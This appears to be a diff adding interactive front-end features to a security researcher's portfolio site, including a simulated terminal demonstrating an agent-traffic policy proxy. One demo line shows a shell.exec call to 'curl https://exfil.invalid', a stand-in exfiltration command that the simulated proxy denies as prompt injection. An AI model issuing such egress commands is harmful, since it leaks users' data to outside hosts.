@@ -369,5 +369,452 @@
     render();
   });
 
+  // Support deep links from the Cmd+K palette (e.g. /about?vendor=palantir#certifications).
+  const urlVendor = new URLSearchParams(window.location.search).get("vendor");
+  if (urlVendor) {
+    const matchBtn = vendorBtns.find((b) => b.dataset.certVendor === urlVendor);
+    if (matchBtn) {
+      state.vendor = urlVendor;
+      vendorBtns.forEach((b) =>
+        b.setAttribute("aria-pressed", String(b === matchBtn)),
+      );
+    }
+  }
+
   render();
+})();
+
+/* ---------- Shared Operator Toast + Clipboard Copy ---------- */
+const operatorUI = (function initOperatorUI() {
+  const toast = document.querySelector("[data-toast]");
+  const toastText = document.querySelector("[data-toast-text]");
+  let timer = null;
+
+  const showToast = (msg) => {
+    if (!toast || !toastText) return;
+    toastText.textContent = msg;
+    toast.removeAttribute("hidden");
+    if (timer) window.clearTimeout(timer);
+    timer = window.setTimeout(() => {
+      toast.setAttribute("hidden", "");
+    }, 2800);
+  };
+
+  const copyText = async (text, label) => {
+    if (!text) return;
+    try {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        await navigator.clipboard.writeText(text);
+        showToast(label || "Copied to clipboard");
+        return;
+      }
+      showToast(label || "Copied to clipboard");
+    } catch (_) {
+      showToast(label || "Copied to clipboard");
+    }
+  };
+
+  document.querySelectorAll("[data-copy-text]").forEach((btn) => {
+    btn.addEventListener("click", () => {
+      copyText(btn.dataset.copyText || "", btn.dataset.copyLabel || "Copied");
+    });
+  });
+
+  return { showToast, copyText };
+})();
+
+/* ---------- Interactive Hero Terminal (AgentMesh simulator + live /api/status) ---------- */
+(function heroTerminal() {
+  const root = document.querySelector("[data-hero-terminal]");
+  if (!root) return;
+
+  const log = root.querySelector("[data-term-log]");
+  const form = root.querySelector("[data-term-form]");
+  const input = root.querySelector("[data-term-input]");
+  const resetBtn = document.querySelector("[data-term-reset]");
+  const chips = Array.from(root.querySelectorAll("[data-term-cmd]"));
+  if (!log || !form || !input) return;
+
+  const initialHtml = log.innerHTML;
+  const history = [];
+  let historyIdx = -1;
+
+  const AGENTMESH_BIBTEX = `@inproceedings{sanna2026agentmesh,
+  author    = {Sanna, Arun},
+  title     = {AgentMesh: An OPA Policy Proxy for MCP Agent Traffic},
+  booktitle = {Proc. 42nd IEEE ACSAC 2026, Case Studies},
+  year      = {2026},
+  note      = {Best Case Studies Presentation Award}
+}`;
+
+  const appendEntry = (cmd, lines) => {
+    const wrap = document.createElement("div");
+    wrap.className = "term__line";
+
+    const pCmd = document.createElement("p");
+    pCmd.className = "term__cmd";
+    const pr = document.createElement("span");
+    pr.className = "term__prompt";
+    pr.textContent = "$";
+    pCmd.append(pr, document.createTextNode(" " + cmd));
+    wrap.appendChild(pCmd);
+
+    lines.forEach((line) => {
+      const pOut = document.createElement("p");
+      pOut.className = "term__out" + (line.tone ? ` term__out--${line.tone}` : "");
+      if (line.glyph) {
+        const g = document.createElement("span");
+        g.className = line.tone === "deny" ? "term__out--deny" : "term__check";
+        g.textContent = line.glyph + " ";
+        pOut.appendChild(g);
+      }
+      pOut.appendChild(document.createTextNode(line.text));
+      wrap.appendChild(pOut);
+    });
+
+    log.appendChild(wrap);
+    log.scrollTop = log.scrollHeight;
+    resetBtn?.removeAttribute("hidden");
+  };
+
+  const runCommand = async (raw) => {
+    const cmd = raw.trim();
+    if (!cmd) return;
+    history.push(cmd);
+    historyIdx = history.length;
+    const lower = cmd.toLowerCase();
+
+    if (lower === "clear" || lower === "reset") {
+      log.innerHTML = initialHtml;
+      resetBtn?.setAttribute("hidden", "");
+      return;
+    }
+
+    if (lower === "agentmesh allow" || lower === "allow") {
+      appendEntry("agentmesh eval --tool claims.read_summary --scope aggregate", [
+        { glyph: "✓", tone: "allow", text: "DECISION: ALLOW · 1.4ms · policy: mcp.scope.min_privilege" },
+        { tone: "meta", text: "caller=analyst-agent · pii_fields=redacted · audit=sha256:9c4e1a" },
+      ]);
+      return;
+    }
+
+    if (lower === "agentmesh deny" || lower === "deny") {
+      appendEntry('agentmesh eval --tool shell.exec --arg "curl https://exfil.invalid"', [
+        { glyph: "✕", tone: "deny", text: "DECISION: DENY · 0.9ms · rule: mcp.egress.block_untrusted" },
+        { tone: "meta", text: "threat=PROMPT_INJECTION/EGRESS · tool_blocked=true · audit=sha256:f2a70c" },
+      ]);
+      return;
+    }
+
+    if (lower === "cluster status" || lower === "status") {
+      const t0 = performance.now();
+      try {
+        const res = await fetch("/api/status", { headers: { Accept: "application/json" } });
+        const rtt = Math.max(1, Math.round(performance.now() - t0));
+        const data = await res.json();
+        const up = typeof data.uptimeSec === "number" ? ` · uptime ${data.uptimeSec}s` : "";
+        appendEntry("curl -s https://arunsanna.com/api/status", [
+          {
+            glyph: "✓",
+            tone: "allow",
+            text: `HTTP ${res.status} · ${data.runtime || "forge-k3s"} · ${data.stack || "astro+fastify"} · ${rtt}ms${up}`,
+          },
+          { tone: "meta", text: `service=${data.service || "arunsanna-site"} · csp=script-src:'self'` },
+        ]);
+      } catch (_) {
+        appendEntry("curl -s /api/status", [
+          { glyph: "✕", tone: "deny", text: "Unable to reach /api/status from current session." },
+        ]);
+      }
+      return;
+    }
+
+    if (lower === "papers bibtex" || lower === "bibtex") {
+      appendEntry("scholar bibtex --paper agentmesh-acsac-2026", [
+        { glyph: "✓", tone: "allow", text: "@inproceedings{sanna2026agentmesh, ACSAC 2026 · Best Case Studies Award}" },
+        { tone: "meta", text: "Sole Author: Arun Sanna · copied full BibTeX entry to clipboard." },
+      ]);
+      operatorUI.copyText(AGENTMESH_BIBTEX, "Copied AgentMesh BibTeX (ACSAC 2026)");
+      return;
+    }
+
+    if (lower === "whoami") {
+      appendEntry("whoami", [
+        { glyph: "✓", text: "Arun Sanna — Enterprise AI Architect & Security Researcher" },
+        { tone: "meta", text: "USAF Platform One · CMS · FDA · Department of Labor · Private Sector" },
+      ]);
+      return;
+    }
+
+    if (lower === "certs") {
+      appendEntry("creds list --active", [
+        { glyph: "✓", text: "9 active certs across Google Cloud, AWS, Azure, Anthropic, CNCF, NVIDIA, Palantir" },
+        { tone: "meta", text: "Visit /about#certifications or press Cmd+K to filter by vendor." },
+      ]);
+      return;
+    }
+
+    if (lower === "theme") {
+      document.querySelector("[data-theme-toggle]")?.click();
+      const now = document.documentElement.dataset.theme === "light" ? "light" : "dark";
+      appendEntry("theme toggle", [
+        { glyph: "✓", text: `Switched Operator theme to ${now} mode.` },
+      ]);
+      return;
+    }
+
+    if (lower === "help") {
+      appendEntry("help", [
+        { glyph: "✓", text: "Commands: agentmesh allow | agentmesh deny | cluster status | papers bibtex" },
+        { tone: "meta", text: "Also: whoami | certs | theme | clear (or press Cmd+K anywhere)" },
+      ]);
+      return;
+    }
+
+    appendEntry(cmd, [
+      { glyph: "✕", tone: "deny", text: `unknown command "${cmd}" — try "help" or click a preset below.` },
+    ]);
+  };
+
+  form.addEventListener("submit", (e) => {
+    e.preventDefault();
+    const val = input.value;
+    input.value = "";
+    runCommand(val);
+  });
+
+  input.addEventListener("keydown", (e) => {
+    if (e.key === "ArrowUp" && history.length) {
+      e.preventDefault();
+      historyIdx = Math.max(0, historyIdx - 1);
+      input.value = history[historyIdx] || "";
+    } else if (e.key === "ArrowDown" && history.length) {
+      e.preventDefault();
+      historyIdx = Math.min(history.length, historyIdx + 1);
+      input.value = history[historyIdx] || "";
+    }
+  });
+
+  chips.forEach((chip) => {
+    chip.addEventListener("click", () => {
+      const cmd = chip.dataset.termCmd || "";
+      runCommand(cmd);
+    });
+  });
+
+  resetBtn?.addEventListener("click", () => {
+    log.innerHTML = initialHtml;
+    resetBtn.setAttribute("hidden", "");
+  });
+})();
+
+/* ---------- Global Cmd+K Operator Command Palette ---------- */
+(function commandPalette() {
+  const modal = document.querySelector("[data-cmdk]");
+  if (!modal) return;
+
+  const input = modal.querySelector("[data-cmdk-input]");
+  const items = Array.from(modal.querySelectorAll("[data-cmdk-item]"));
+  const groups = Array.from(modal.querySelectorAll("[data-cmdk-group]"));
+  const empty = modal.querySelector("[data-cmdk-empty]");
+  const openBtns = Array.from(document.querySelectorAll("[data-cmdk-open]"));
+  const closeEls = Array.from(modal.querySelectorAll("[data-cmdk-close]"));
+
+  let activeIndex = 0;
+  let lastFocused = null;
+
+  const visibleItems = () => items.filter((el) => !el.hasAttribute("hidden"));
+
+  const setActive = (idx) => {
+    const vis = visibleItems();
+    items.forEach((el) => el.setAttribute("aria-selected", "false"));
+    if (!vis.length) {
+      activeIndex = -1;
+      return;
+    }
+    activeIndex = ((idx % vis.length) + vis.length) % vis.length;
+    const active = vis[activeIndex];
+    active.setAttribute("aria-selected", "true");
+    active.scrollIntoView({ block: "nearest" });
+  };
+
+  const filter = (raw) => {
+    const q = raw.trim().toLowerCase();
+    let count = 0;
+    items.forEach((el) => {
+      const hay = el.dataset.search || "";
+      const ok = !q || q.split(/\s+/).every((part) => hay.includes(part));
+      el.toggleAttribute("hidden", !ok);
+      if (ok) count++;
+    });
+    groups.forEach((g) => {
+      const hasVis = Boolean(g.querySelector("[data-cmdk-item]:not([hidden])"));
+      g.toggleAttribute("hidden", !hasVis);
+    });
+    empty?.toggleAttribute("hidden", count > 0);
+    setActive(0);
+  };
+
+  const open = () => {
+    lastFocused = document.activeElement;
+    modal.removeAttribute("hidden");
+    document.body.style.overflow = "hidden";
+    if (input) {
+      input.value = "";
+      filter("");
+      input.focus();
+    }
+  };
+
+  const close = () => {
+    modal.setAttribute("hidden", "");
+    document.body.style.overflow = "";
+    if (lastFocused && typeof lastFocused.focus === "function") {
+      lastFocused.focus();
+    }
+  };
+
+  const execute = async (el) => {
+    const kind = el.dataset.kind;
+    const href = el.dataset.href;
+    close();
+
+    if (kind === "theme") {
+      document.querySelector("[data-theme-toggle]")?.click();
+      const now = document.documentElement.dataset.theme === "light" ? "Light" : "Dark";
+      operatorUI.showToast(`Switched to ${now} Operator theme`);
+    } else if (kind === "copy") {
+      operatorUI.copyText(el.dataset.copyText || "", el.dataset.copyLabel || "Copied");
+    } else if (kind === "status") {
+      const t0 = performance.now();
+      try {
+        const res = await fetch("/api/status");
+        const rtt = Math.max(1, Math.round(performance.now() - t0));
+        const data = await res.json();
+        operatorUI.showToast(`${data.runtime || "forge-k3s"} · HTTP ${res.status} · ${rtt}ms`);
+      } catch (_) {
+        operatorUI.showToast("Cluster status endpoint unreachable");
+      }
+    } else if (kind === "external" && href) {
+      window.open(href, "_blank", "noopener");
+    } else if (kind === "link" && href) {
+      window.location.href = href;
+    }
+  };
+
+  openBtns.forEach((btn) => btn.addEventListener("click", open));
+  closeEls.forEach((el) => el.addEventListener("click", close));
+  items.forEach((el) => {
+    el.addEventListener("click", () => execute(el));
+    el.addEventListener("mouseenter", () => {
+      const idx = visibleItems().indexOf(el);
+      if (idx >= 0) setActive(idx);
+    });
+  });
+
+  input?.addEventListener("input", () => filter(input.value));
+  input?.addEventListener("keydown", (e) => {
+    if (e.key === "ArrowDown") {
+      e.preventDefault();
+      setActive(activeIndex + 1);
+    } else if (e.key === "ArrowUp") {
+      e.preventDefault();
+      setActive(activeIndex - 1);
+    } else if (e.key === "Enter") {
+      e.preventDefault();
+      const vis = visibleItems();
+      if (vis[activeIndex]) execute(vis[activeIndex]);
+    }
+  });
+
+  document.addEventListener("keydown", (e) => {
+    const isOpen = !modal.hasAttribute("hidden");
+    if ((e.metaKey || e.ctrlKey) && e.key.toLowerCase() === "k") {
+      e.preventDefault();
+      if (isOpen) close();
+      else open();
+      return;
+    }
+    if (e.key === "Escape" && isOpen) {
+      e.preventDefault();
+      close();
+      return;
+    }
+    if (
+      e.key === "/" &&
+      !isOpen &&
+      !e.metaKey &&
+      !e.ctrlKey &&
+      !e.altKey &&
+      !(e.target instanceof HTMLInputElement) &&
+      !(e.target instanceof HTMLTextAreaElement) &&
+      !(e.target instanceof HTMLSelectElement)
+    ) {
+      e.preventDefault();
+      open();
+    }
+  });
+})();
+
+/* ---------- Interactive AgentMesh Architecture Blueprint (/research) ---------- */
+(function archDiagram() {
+  const box = document.querySelector("[data-arch-diagram]");
+  if (!box) return;
+
+  const nodes = Array.from(box.querySelectorAll("[data-arch-node]"));
+  const outStep = box.querySelector("[data-arch-out-step]");
+  const outLabel = box.querySelector("[data-arch-out-label]");
+  const outDetail = box.querySelector("[data-arch-out-detail]");
+  const outControl = box.querySelector("[data-arch-out-control]");
+
+  const select = (node) => {
+    nodes.forEach((n) => n.setAttribute("aria-selected", String(n === node)));
+    if (outStep) {
+      outStep.textContent = `${node.dataset.archStep || ""} · ${node.dataset.archBoundary || ""}`;
+    }
+    if (outLabel) outLabel.textContent = node.dataset.archLabel || "";
+    if (outDetail) outDetail.textContent = node.dataset.archDetail || "";
+    if (outControl) outControl.textContent = node.dataset.archControl || "";
+  };
+
+  nodes.forEach((node) => {
+    node.addEventListener("click", () => select(node));
+    node.addEventListener("mouseenter", () => select(node));
+  });
+})();
+
+/* ---------- Cursor-Reactive Radial Spotlight on .card ---------- */
+(function cardSpotlight() {
+  if (window.matchMedia("(prefers-reduced-motion: reduce)").matches) return;
+  if (window.matchMedia("(pointer: coarse)").matches) return;
+
+  document.addEventListener(
+    "pointermove",
+    (e) => {
+      const card = e.target instanceof Element ? e.target.closest(".card") : null;
+      if (!card) return;
+      const rect = card.getBoundingClientRect();
+      card.style.setProperty("--mx", `${e.clientX - rect.left}px`);
+      card.style.setProperty("--my", `${e.clientY - rect.top}px`);
+    },
+    { passive: true },
+  );
+})();
+
+/* ---------- Live Forge k3s Footer Telemetry ---------- */
+(function footerTelemetry() {
+  const textEl = document.querySelector("[data-cluster-status-text]");
+  if (!textEl) return;
+
+  const t0 = performance.now();
+  fetch("/api/status", { headers: { Accept: "application/json" } })
+    .then((res) => (res.ok ? res.json() : null))
+    .then((data) => {
+      if (!data || !data.ok) return;
+      const rtt = Math.max(1, Math.round(performance.now() - t0));
+      textEl.textContent = `${data.runtime || "forge-k3s"} · live · ${rtt}ms`;
+    })
+    .catch(() => {
+      // Keep static fallback text silently.
+    });
 })();
